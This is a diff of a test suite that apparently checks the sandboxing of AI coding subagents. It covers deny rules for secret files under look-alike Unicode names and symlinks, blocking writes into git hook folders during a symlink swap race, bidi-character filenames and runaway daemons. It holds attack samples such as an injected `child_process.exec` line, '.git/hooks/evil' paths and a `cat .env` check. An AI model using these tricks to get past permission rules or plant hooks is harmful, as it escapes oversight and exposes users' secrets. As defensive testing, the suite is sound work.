+      ok(parts.length > 1 && whole.length === parts[0].total && whole.split('\n').length - 1 === di.diff.lines && parts.every((x) => x.lines === di.diff.lines) && /\+require\('child_process'\)\.exec\('evil'\)/.test(whole) && !parts[0].text.includes('zz.js') && whole.includes('+line 4000 of the long one'), 'a change longer than its first part: read on to its end, with nothing left out, and the card knows how many lines there are', { parts: parts.length, total: parts[0].total, lines: di.diff.lines })
+      ok(di.diff.long === true && di.diff.notText.join() === 'logo.png' && whole.includes('safe \u27e8U+202E\u27e9elif.exe\u27e8U+2066\u27e9 \u27e8U+200B\u27e9') && !/[\u202e\u2066\u200b]/.test(whole), 'a file that isn\'t text is named as one that can\'t be shown, and characters that hide or turn text are written out', { diff: di.diff })
+      ok(d1.diff.length <= 12_000 && /call get_subagent with diffFrom=\d+/.test(d1.diffShown || '') && whole.startsWith(d1.diff), 'the agent is told its diff goes on, and where from', d1.diffShown)
+      const next = await ms.getSubagent(B, d1.id, { diffFrom: d1.diff.length })
+      ok(whole.slice(d1.diff.length).startsWith(next.diff) && next.diff.length > 0, 'and gets the rest from there', next.diffShown)
+      if (IS_MAC) {
+        const no = await apply(B, d1.id, { by: 'person', anyway: true }).catch((e) => ({ code: e.code, error: e.message }))
+        ok(no.code === 'unseen' && new RegExp(di.diff.lines.toLocaleString('en-US')).test(no.error) && !fs.existsSync(path.join(repo, 'zz.js')), 'applying it without the rest having been offered: refused, saying how much there is', no)
+        const all = await apply(B, d1.id, { by: 'person', anyway: true, all: true })
+        ok(all.applied === 'applied' && fs.existsSync(path.join(repo, 'zz.js')) && fs.readFileSync(path.join(repo, 'logo.png')).length === 10, 'and all of it applied once chosen so', all)
+        git(repo, 'clean', '-fdq'); git(repo, 'checkout', '-q', '--', '.')
+      } else await apply(B, d1.id, { discard: true })
+      const big = await change(B, 'fill huge.md: 12000')
+      ok(/over 256 KB/.test(item(B, big.id).blocked || '') && ms.diffOf(B, big.id).total > 256 * 1024 && ms.diffOf(B, big.id).next > 0, 'one too large to apply can still be read', item(B, big.id).diff)
+      await apply(B, big.id, { discard: true })
+    })
+
+    // High 3. Your rules, wherever the file is and whatever it's called.
+    await part('your rules, wherever and however', async () => {
+      const nest = makeRepo('nested', files)
+      for (const rule of ['Read(secrets/**)', 'Read(./secrets/**)', 'Read(secrets/*)', 'Read(secrets/)', '*(secrets/**)']) {
+        rules({ deny: [rule] })
+        const r = await see(nest)
+        ok(r.status === 'done' && !has(r, 'TOP WORDS', 'NESTED WORDS').length && has(r, 'REAL WORDS').length, `${rule}: a folder of that name lower down is kept too`, r.error || r.leftOut)
+      }
+      const names = makeRepo('odd-names', files)
+      rules({ ask: ['Read(./secrets/**)', 'Read(*.key)'] })
+      git(names, 'config', 'core.precomposeunicode', 'false')
+      const blob = git(names, 'rev-parse', 'HEAD:hello.txt').trim()
+      const odd = ['\u017fecrets/top.txt', 'server.\u212aey', 'SECRETS/TOP.txt']
+      for (const p of odd) git(names, 'update-index', '--add', '--cacheinfo', `100644,${blob},${p}`)
+      const o1 = await see(names, odd)
+      ok(o1.status === 'done' && !has(o1, 'TOP WORDS', 'KEY WORDS').length, 'the same files by other names the disk takes for them (\u017fecrets, the Kelvin sign), put in git\'s index: kept too', o1.error || o1.leftOut)
+      if (IS_MAC) {
+        const spelled = await c.asOnDisk(fs.realpathSync(names), [...odd, 'gone/x.txt', 'hello.txt'])
+        ok(odd.every((p) => spelled.get(p).at === (p.startsWith('server') ? 'server.key' : 'secrets/top.txt')) && spelled.get('gone/x.txt').there === false && spelled.get('hello.txt').at === 'hello.txt', 'each is taken by the disk\'s own spelling', [...spelled])
+      }
+      // (In a worktree, Claude Code reads the main checkout's settings.local.json.)
+      const mainOne = makeRepo('main-checkout', files)
+      const tree = path.join(scratch, 'repos', 'main-checkout-side')
+      git(mainOne, 'worktree', 'add', '-q', '-b', 'side', tree)
+      fs.mkdirSync(path.join(mainOne, '.claude'))
+      fs.writeFileSync(path.join(mainOne, '.claude', 'settings.local.json'), JSON.stringify({ permissions: { deny: ['Read(./secrets/**)', 'Read(/server.key)'] } }))
+      fs.rmSync(settings, { force: true })
+      const t1 = await see(tree)
+      ok(t1.status === 'done' && !has(t1, 'TOP WORDS', 'KEY WORDS').length && has(t1, 'REAL WORDS').length, 'on a branch of its own (a worktree): the main checkout\'s own settings.local.json holds', t1.error || t1.leftOut)
+      fs.mkdirSync(path.join(mainOne, 'packages', 'api', 'data')); fs.writeFileSync(path.join(mainOne, 'packages', 'api', 'server.key'), 'KEY WORDS\n'); fs.writeFileSync(path.join(mainOne, 'packages', 'api', 'keep.txt'), 'x\n')
+      const t2 = await run(on(path.join(mainOne, 'packages', 'api')), 'show server.key\nshow secrets/k.txt')
+      ok(t2.status === 'done' && !has(t2, 'KEY WORDS', 'NESTED WORDS').length, 'started in a folder of a repository: the settings at its top hold there', t2.error || t2.leftOut)
+      // (Through a link: from outside, in the folder, by a pattern, and for what may be changed.)
+      if (!IS_WIN) {
+        const linked = makeRepo('through-links', files)
+        fs.symlinkSync(linked, path.join(HOME, 'proj'))
+        fs.symlinkSync('data', path.join(linked, 'conf'))
+        fs.mkdirSync(path.join(linked, 'links')); fs.symlinkSync('../deep/er/place', path.join(linked, 'links', 'one'))
+        fs.symlinkSync('server.key', path.join(linked, 'cert'))
+        for (const [rule, words] of [['Read(~/proj/secrets/**)', 'TOP WORDS'], [`Read(/${linked}/conf/**)`, 'REAL WORDS'], ['Read(conf/**)', 'REAL WORDS'], ['Read(links/*/key.txt)', 'PLACE WORDS'], ['Read(cert)', 'KEY WORDS']]) {
+          rules({ deny: [rule] })
+          const r = await see(linked)
+          ok(r.status === 'done' && !has(r, words).length && has(r, 'hello.txt says: hi').length, `${rule.replace(linked, '…')}, written through a link: the files it really names are kept`, r.error || r.leftOut)
+        }
+        fs.rmSync(settings, { force: true })
+        fs.mkdirSync(path.join(linked, '.claude')); fs.writeFileSync(path.join(linked, '.claude', 'settings.json'), JSON.stringify({ permissions: { deny: ['Read(/conf/real.txt)'] } }))
+        const own = await see(linked)
+        ok(own.status === 'done' && !has(own, 'REAL WORDS').length && has(own, 'TOP WORDS').length, 'and so with a rule of the folder\'s own, from its top', own.error || own.leftOut)
+        fs.rmSync(path.join(linked, '.claude'), { recursive: true })
+        rules({ deny: ['Edit(conf/**)'] })
+        const w = await change(on(linked), 'write data/new.txt: x\nwrite hello.txt: y')
+        ok(item(`w9:r${ps}`, w.id)?.denied?.join() === 'data/new.txt', 'and a change to one is a person\'s to apply', item(`w9:r${ps}`, w.id)?.denied)
+        await apply(`w9:r${ps}`, w.id, { discard: true })
+        fs.unlinkSync(path.join(HOME, 'proj'))
+      }
+      // (Ignored files a check asks for: never one your rules keep.)
+      const inc = makeRepo('include-kept', { 'hello.txt': 'hi\n', '.gitignore': '.env\n.env.test\n', '.worktreeinclude': '.env\n.env.test\n' })
+      fs.writeFileSync(path.join(inc, '.env'), 'KEY=made-up\n'); fs.writeFileSync(path.join(inc, '.env.test'), 'TEST=made-up\n')
+      rules({ deny: ['Read(.env)'] })
+      if (!IS_WIN) {
+        const I = on(inc)
+        const i1 = await okd(I, { kind: 'claude', role: 'Include', prompt: 'write hello.txt: x', mode: 'worktree', verifyCommand: 'cat .env .env.test' })
+        ok(/TEST=made-up/.test(i1.quality?.check?.output || '') && !/KEY=/.test(i1.quality.check.output), 'a file .worktreeinclude names isn\'t in a check\'s copy when your rules keep it from your agents', i1.quality?.check?.output)
+        await apply(I, i1.id, { discard: true })
+        const X = makeRepo('codex-own', { ...files, '.codex/config.toml': 'default_permissions = "p"\n[permissions.p.filesystem.":workspace_roots"]\n"secrets/**" = "deny"\n' })
+        const x1 = await see(X, [], 'claude', 'codex')
+        ok(x1.status === 'failed' && /This folder's Codex settings have permissions of their own/.test(x1.error), 'Codex asking in a folder with permissions of its own for it: no subagent without them, saying why', x1.error)
+      }
+      fs.rmSync(settings, { force: true })
+    })
+
+    // High 5. A rule never stops the server, however it's written.
+    await part('rules made to be slow', async () => {
+      let worst = 0
+      let last = Date.now()
+      const beat = setInterval(() => { worst = Math.max(worst, Date.now() - last); last = Date.now() }, 10)
+      const awkward = makeRepo('awesome-machine-learning-examples-for-beginners', files)
+      fs.mkdirSync(path.join(awkward, '.claude'))
+      const theirs = (deny) => fs.writeFileSync(path.join(awkward, '.claude', 'settings.json'), JSON.stringify({ permissions: { deny } }))
+      theirs([`Read(//${path.dirname(awkward).slice(1)}/${'*?'.repeat(12)}Z/x)`, `Read(//${path.dirname(awkward).slice(1)}/${'*e'.repeat(40)}*Z/x)`, `Read(${' '.repeat(900)}`])
+      const s1 = await see(awkward)
+      ok(s1.status === 'done' && has(s1, 'REAL WORDS').length, 'rules made of many * and ?: read, and the subagent goes on', s1.error)
+      theirs(Array.from({ length: 2001 }, (_, i) => `Read(x${i})`))
+      const s2 = await see(awkward)
+      theirs([`Read(${'x'.repeat(1001)})`])
+      const s3 = await see(awkward)
+      ok([s2, s3].every((x) => x.status === 'failed' && /more deny and ask rules, or longer ones, than Bridge AI can keep a subagent to/.test(x.error)), 'too many rules, or too long: refused, saying why, never read in part', [s2.error, s3.error])
+      const t0 = Date.now()
+      ok(!l.ownPermissions('\n'.repeat(300_000)) && !l.ownPermissions(`${' '.repeat(300_000)}x`) && l.ownPermissions('a = 1\n [permissions.mine]\n') && l.ownPermissions('\tdefault_permissions = "x"') && !c.safePath(`${'. '.repeat(2000)}/x/.git`) && Date.now() - t0 < 500, 'nor does a settings file of blank lines, or a name of dots', Date.now() - t0)
+      const same = [['a*c', 'abbc', true], ['a*c', 'abbd', false], ['*', 'x', true], ['**', 'x', true], ['?b', 'ab', true], ['?', '', false], ['[ab]c', 'bc', true], ['a\\*', 'a*', true], ['a\\*', 'ab', false], ['SECRETS', '\u017fecrets', true], ['*a*b*c', 'xxaxxbxxc', true], ['*a*b*c', 'xxaxxcxxb', false], ['*.env', '.env', true], ['x[', 'x[', true]]
+      ok(same.every(([p, n, want]) => l.like(p, n) === want), 'a pattern still names what it says', same.filter(([p, n, want]) => l.like(p, n) !== want))
+      clearInterval(beat)
+      ok(worst < 1000, 'and Bridge AI answered all the while', `${worst} ms at the longest`)
+    })
+
+    // Medium 6. Applying never writes in a git folder, whatever a folder is swapped for as it runs; and
+    // not at all where no sandbox holds it.
+    await part('applying, and git folders', async () => {
+      if (IS_MAC) {
+        const top = fs.realpathSync(makeRepo('apply-never', { 'hello.txt': 'hi\n', 'src/keep.txt': 'k\n', 'sub/x.txt': 'x\n' }))
+        fs.mkdirSync(path.join(top, 'sub', '.GIT', 'hooks'), { recursive: true }); fs.mkdirSync(path.join(top, '.Claude'))
+        fs.writeFileSync(path.join(top, 'src', 'keep.txt'), 'changed\n')
+        const into = (at, never) => g.withFiles(top, (git1) => git1(['diff', `--output=${path.join(top, at)}`], { write: true, plain: true, only: top, never })).then((r) => r.ok && fs.existsSync(path.join(top, at)))
+        const got = {}
+        for (const at of ['ok.txt', '.git/hooks/evil', '.git/evil', 'sub/.GIT/hooks/evil', '.gitish/ok', '.Claude/evil', 'src/claude.md']) { if (at === '.gitish/ok') fs.mkdirSync(path.join(top, '.gitish')); got[at] = await into(at, ['.git', '.claude', 'claude.md']) }
+        ok(got['ok.txt'] && got['.gitish/ok'] && !got['.git/hooks/evil'] && !got['.git/evil'] && !got['sub/.GIT/hooks/evil'] && !got['.Claude/evil'] && !got['src/claude.md'], 'what applies a change can write the folder, and nothing in a git folder there at any depth, nor a tool\'s settings when it changes none', got)
+        const flip = fs.realpathSync(makeRepo('apply-flip', { 'hello.txt': 'hi\n', 'src/keep.txt': 'k\n' }))
+        fs.writeFileSync(path.join(flip, 'src', 'pre-commit'), '#!/bin/sh\n', { mode: 0o755 }); git(flip, 'add', '.')
+        const patch = git(flip, 'diff', '--cached', '--binary')
+        const hooks = path.join(flip, '.git', 'hooks'); fs.rmSync(hooks, { recursive: true, force: true }); fs.mkdirSync(hooks)
+        let refused = 0
+        let tries = 0
+        for (const end = Date.now() + 12_000; Date.now() < end; tries++) {
+          for (const x of ['src', 'other']) fs.rmSync(path.join(flip, x), { recursive: true, force: true })
+          git(flip, 'reset', '-q', '--hard'); fs.symlinkSync(hooks, path.join(flip, 'other'))
+          const swap = spawn('/usr/bin/perl', ['-e', `chdir ${JSON.stringify(flip)}; my($a,$b)=("src\\0","other\\0"); my $end=time+5; while(time<$end){ for(1..200){ syscall(488,-2,$a,-2,$b,2) } }`], { stdio: 'ignore' })
+          await sleep(15)
+          const r = await c.applyTo({ from: flip }, patch, { files: ['src/pre-commit'] })
+          if (/not permitted/.test(r.err)) refused++
+          swap.kill('SIGKILL'); await new Promise((x) => (swap.exitCode !== null || swap.signalCode ? x() : swap.once('exit', x)))
+          if (fs.readdirSync(hooks).length) break
+        }
+        ok(tries > 5 && !fs.readdirSync(hooks).length, 'a folder swapped for a link to .git/hooks and back as a change is applied: never an executable there', { tries, refused, hooks: fs.readdirSync(hooks) })
+      }
+      ms.configure({ applies: false })
+      const L = on(repo, 'edits')
+      const l1 = await okd(L, { kind: 'claude', role: 'Elsewhere', prompt: 'write hello.txt: from a worker\nbytes logo.png', mode: 'worktree', verifyCommand: IS_WIN ? 'ver' : 'true' })
+      const l2 = await ms.applySubagent(L, l1.id)
+      const l3 = await ms.applySubagent(L, l1.id, { by: 'person', anyway: true, all: true }).catch((e) => ({ code: e.code, error: e.message }))
+      const li = item(L, l1.id)
+      ok(!l2.applied && !l2.waiting && /only on a Mac for now/.test(l2.message) && l3.code === 'notHere' && /only on a Mac for now/.test(l3.error) && read(path.join(repo, 'hello.txt')) === 'hi\n', 'where no sandbox holds it (Linux, Windows): nothing is applied, by the agent or the person, saying so', { l2, l3 })
+      ok(li.applyOff === true && !li.canApply && li.applyAs === null && li.canDiscard && li.needs === null && /\+from a worker/.test(ms.diffOf(L, l1.id).text), 'the card says it\'s off, and still has the changes to read and to discard', { applyOff: li.applyOff, canApply: li.canApply, needs: li.needs })
+      const copied = ms.diffOf(L, l1.id, { whole: true }).patch
+      execFileSync('git', ['apply', '-'], { cwd: repo, input: copied })
+      ok(read(path.join(repo, 'hello.txt')) === 'from a worker\n' && fs.readFileSync(path.join(repo, 'logo.png')).length === 10, 'and to copy, as a patch git applies')
+      await apply(L, l1.id, { discard: true })
+      git(repo, 'clean', '-fdq'); git(repo, 'checkout', '-q', '--', '.')
+      ms.configure({ applies: true })
+      ok(IS_MAC || !item(L, l1.id).canApply, 'which nothing turns on there')
+    })
+
+    // Medium 7. Settings and instructions tools follow, by any name the disk takes for theirs.
+    await part('what tools follow', async () => {
+      const heldOnes = ['.mcp.j\u017fon', '.v\u017fcode/tasks.json', '.hu\u017fky/pre-commit', '.g\u200citattributes', '.opencode/plugin/x.js', 'opencode.json', '.qwen/settings.json', '.grok/settings.json', '.agents/skills/x/SKILL.md', '.kiro/settings/mcp.json', '.roo/mcp.json', '.cargo/config.toml', 'mise.toml', '.pnpmfile.cjs', 'CLAUDE.md', 'pkg/AGENTS.md', 'Agents.md.', '.yarn/releases/y.cjs', '.mvn/extensions.xml', 'bunfig.toml', '.bazelrc', '.envrc', '.claude.json', '.config/git/config', '.gitconfig', '.zshrc', '.yarnrc', '.pnp.cjs', '.pre-commit-config.yaml', 'lefthook.yml', '.lefthook-local.toml', 'gradle/wrapper/gradle-wrapper.properties', '.mvn/wrapper/maven-wrapper.properties', '.devcontainer.json', '.ripgreprc', 'pyrightconfig.json', 'x/HEAD', 'x/config', 'x/hooks/post-checkout']
+      const inOne = c.heldIn({ from: fs.realpathSync(repo) }, heldOnes)
+      const plainOnes = ['src/index.js', 'docs/claude.txt', 'lefthook.js', 'github.md', 'config/app.json', 'components/Head/index.jsx', 'docs/heading.md', 'cargo.toml', 'agents/list.md']
+      ok(inOne.length === heldOnes.length && !c.heldIn({ from: fs.realpathSync(repo) }, plainOnes).length, 'held: agents\' and editors\' settings and instructions, package managers\', shells\', hooks\', and a git folder with no .git around it; and nothing else', { missed: heldOnes.filter((f) => !inOne.includes(f)), wrongly: c.heldIn({ from: fs.realpathSync(repo) }, plainOnes) })
+      fs.mkdirSync(path.join(repo, 'fixtures', 'one.git'), { recursive: true }); fs.writeFileSync(path.join(repo, 'fixtures', 'one.git', 'HEAD'), 'ref: refs/heads/main\n')
+      ok(c.heldIn({ from: fs.realpathSync(repo) }, ['fixtures/one.git/config', 'fixtures/x']).join() === 'fixtures/one.git/config', 'one that\'s in the folder already, too')
+      fs.rmSync(path.join(repo, 'fixtures'), { recursive: true })
+    })
+
+    // Medium 8. A check that leaves a program holding its output ends, and frees its place.
+    await part('a check that leaves a program', async () => {
+      if (!IS_WIN) {
+        const pids = path.join(HOME, 'daemons')
+        const daemon = `/usr/bin/perl -e 'use POSIX; exit if fork; setsid; open F, ">>", "${pids}"; print F "$$\\n"; close F; sleep 60'`
+        const D = on(repo)
+        const go = async (cmd) => { const r = await change(D, 'write a.txt: x', { verifyCommand: cmd }); await answerCheck(D, r.id, { ok: true }); return r.id }
+        const three = [await go(`${daemon}; true`), await go(`${daemon}; true`), await go(`${daemon}; false`)]
+        const t = Date.now()
+        const ended = await until(() => three.every((id) => item(D, id).status !== 'running'), 15_000, 50)
+        ok(ended && three.map((id) => item(D, id).check.state).join() === 'passed,passed,failed' && Date.now() - t < 10_000, 'a check that leaves a program holding its output: over once it has ended, with its own result', three.map((id) => item(D, id).check.state))
+        ok(item(D, three[0]).steps.some((x) => /left a program running on this computer/.test(x.text || '')), 'and it says a program was left running', item(D, three[0]).steps.map((x) => x.text))
+        for (const id of three) await apply(D, id, { discard: true })
+        process.env.BRIDGE_TEST_SUBAGENT_TIMEOUT_MS = '1500'
+        const slow = await go(`${daemon}; sleep 30`)
+        const over = await until(() => item(D, slow).status !== 'running', 12_000, 50)
+        delete process.env.BRIDGE_TEST_SUBAGENT_TIMEOUT_MS
+        ok(over && item(D, slow).check.state === 'timeout', 'one past its limit: ended, whoever holds its output', item(D, slow).check)
+        await apply(D, slow, { discard: true })
+        const stop = [await go(`${daemon}; sleep 30`), await go(`${daemon}; sleep 30`), await go(`${daemon}; sleep 30`)]
+        await until(() => stop.every((id) => item(D, id).check.state === 'running'), 5000, 50); await sleep(400)
+        for (const id of stop) await ms.cancelSubagent(D, id)
+        const free = await until(async () => (await run(D, 'show hello.txt')).status === 'done', 8000, 200)
+        ok(free && stop.every((id) => item(D, id).status === 'stopped'), 'three stopped the same: their places are free again', stop.map((id) => item(D, id).status))
+        for (const pid of (read(pids) || '').split('\n').filter(Boolean)) try { process.kill(Number(pid), 'SIGKILL') } catch { /* ended */ }
+        ms.setWorkers(D, [])
+      }
+    })
+
+    // Medium 9. A copy however deep, emptied through its own open folders; and one that can't be is said.
+    await part('a copy that\'s hard to remove', async () => {
+      if (IS_MAC) {
+        const at = path.join(fs.realpathSync(scratch), 'deep')
+        const kept = path.join(fs.realpathSync(scratch), 'deep-kept'); fs.mkdirSync(kept); fs.writeFileSync(path.join(kept, 'mine'), 'mine\n')
+        const build = () => { fs.mkdirSync(path.join(at, ...Array(300).fill('d')), { recursive: true }); for (const n of [0, 60, 130, 299]) { fs.writeFileSync(path.join(at, ...Array(n).fill('d'), 'f'), 'x'); fs.symlinkSync(kept, path.join(at, ...Array(n).fill('d'), 'out')) } }
+        const open = () => fs.readdirSync('/dev/fd').length
+        build()
+        const base = open()
+        let most = 0
+        // (As Linux names an open folder, /proc/self/fd/n: here by the disk's own number for it.)
+        await c.emptied(at, { by: async (h) => { most = Math.max(most, open() - base); const st = await h.stat({ bigint: true }); return `/.vol/${st.dev}/${st.ino}/` } })
+        ok(!fs.existsSync(at) && fs.readdirSync(kept).join() === 'mine' && most < 80, 'a copy 300 folders deep is removed through its open folders (Linux\'s way), with no more than 80 open at once, and nothing a link in it leads to', { left: fs.existsSync(at), most })
+        build()
+        await c.emptied(at)
+        ok(fs.existsSync(path.join(at, 'd', 'd')) && fs.readdirSync(kept).join() === 'mine', 'with no /proc to go through: left as it is')
+        ok(await c.remove(at) === true && !fs.existsSync(at), 'and removed says so once it is')
+        fs.mkdirSync(path.join(at, 'in'), { recursive: true }); fs.writeFileSync(path.join(at, 'in', 'f'), 'x'); execFileSync('/usr/bin/chflags', ['uchg', path.join(at, 'in', 'f')]); fs.chmodSync(path.join(at, 'in'), 0)
+        ok(await c.remove(at) === true && !fs.existsSync(at), 'one a worker locked, or closed to you: opened and removed')
+        const N = on(repo)
+        const n1 = await change(N, 'write hello.txt: x')
+        const home = path.join(fs.realpathSync(COPIES), N.replace(':', '-'))
+        execFileSync('/usr/bin/chflags', ['uchg', home])
+        await apply(N, n1.id, { discard: true })
+        ok(item(N, n1.id).steps.some((x) => /couldn't be removed from this computer yet/.test(x.text || '')), 'a copy that can\'t be removed: said, not left without a word', item(N, n1.id).steps.map((x) => x.text))
+        execFileSync('/usr/bin/chflags', ['nouchg', home])
+        fs.rmSync(home, { recursive: true, force: true })
+      }
+    })
+
+    // The small ones. Stop while it's being applied; your own ignore list; the runs so far, kept.
+    await part('the small ones', async () => {
+      if (IS_MAC) {
+        const S = on(repo)
+        const s4 = await change(S, 'write hello.txt: stopped?')
+        const going = apply(S, s4.id, { by: 'person', anyway: true })
+        const st = await ms.cancelSubagent(S, s4.id).catch((e) => ({ code: e.code, error: e.message }))
+        const done1 = await going
+        ok(st.code === 'applying' && /being put in your folder now/.test(st.error) && done1.applied === 'applied' && item(S, s4.id).status === 'done' && item(S, s4.id).applied === 'applied', 'Stop while its changes are being applied: says so, and it\'s never both stopped and applied', { st, status: item(S, s4.id).status })
+        git(repo, 'checkout', '-q', '--', '.')
+      }
+      fs.mkdirSync(path.join(HOME, '.config', 'git'), { recursive: true }); fs.writeFileSync(path.join(HOME, '.config', 'git', 'ignore'), '*.log\nnotes/\n')
+      const mineToo = makeRepo('my-ignores', { 'a.txt': 'a\n', '.gitignore': 'dist/\n' })
+      fs.mkdirSync(path.join(mineToo, 'notes')); fs.writeFileSync(path.join(mineToo, 'notes', 'n.md'), 'n\n'); git(mineToo, 'add', '-f', 'notes/n.md'); git(mineToo, 'commit', '-qm', 'n')
+      rules({ deny: ['Read(./nothing/**)'] })
+      const G = on(mineToo)
+      const g1 = await run(G, 'show notes/n.md')
+      const g2 = await change(G, 'write notes/new.md: x\nwrite dist/out.js: x\nwrite a.txt: b')
+      ok(!g1.leftOut && /n\.md says: n/.test(g1.result) && g2.quality.filesChanged.join() === 'a.txt,notes/new.md' && /new files that git ignores in this folder \(dist\/\)/.test(g2.quality.warnings.join()), 'your own ignore list isn\'t "your settings", a new file it names is among the changes, and one the folder\'s own ignores is said', { left: g1.leftOut, files: g2.quality?.filesChanged, warnings: g2.quality?.warnings })
+      await apply(G, g2.id, { discard: true })
+      fs.rmSync(settings, { force: true }); fs.rmSync(path.join(HOME, '.config'), { recursive: true })
+      const saved = JSON.parse(read(path.join(DATA, 'subagents-runs.json')) || '{}')
+      const again = await import('../../server/multisubagent.js?budget')
+      again.configure({ url: () => `http://127.0.0.1:${port}`, findAgent: async (id) => panes.get(id) || null })
+      const T = 'w5:budget'
+      const t9 = []
+      for (let i = 0; i < 10; i++) { const r = await again.runSubagent(T, { kind: 'claude', role: `after ${i}`, prompt: 'x', mode: 'readonly' }); t9.push(r.status); if (r.status === 'waiting') { await again.answerBudget(T, { ok: false }); break } }
+      ok(saved[T]?.used === 12 && saved[T].allowed === 20 + 0 && t9.join() === [...Array(8).fill('done'), 'waiting'].join(), 'after a restart, a session goes on from the runs it had', { saved: saved[T], t9 })
+    })
+
+    ok(!copies().length, 'nothing left behind', [...panes.keys()].flatMap((p) => ms.listForPane(p).filter((x) => copies().includes(x.id)).map((x) => [p, x.description, x.brief?.slice(0, 60), x.status])))
+  }
 
   await part('the MCP server', async () => {
     const repo = makeRepo('mcp')
